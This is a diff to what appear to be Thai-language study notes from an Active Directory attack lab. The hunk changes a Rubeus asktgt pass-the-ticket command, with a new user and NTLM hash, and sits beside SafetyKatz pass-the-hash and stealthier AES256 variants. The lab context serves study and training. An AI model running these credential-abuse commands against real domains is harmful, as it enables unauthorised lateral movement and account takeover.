@@ -31,7 +31,7 @@ SafetyKatz.exe "sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.l
 
 ```powershell
 # แบบที่ 1 — ใช้ NTLM Hash (ไม่ต้องการสิทธิ์ Admin)
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:dcorp-adminsrv /rc4:b5f451985fd34d58d5120816d31b5565 /domain:dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:dcorp-dc /rc4:10cf8de4df81b6d2cfe8d2df39762566 /domain:dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 
 # แบบที่ 2 — ใช้ AES256 (เงียบกว่า แต่ต้องการสิทธิ์ Admin)
 Rubeus.exe asktgt /user:administrator /aes256:abc123... /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
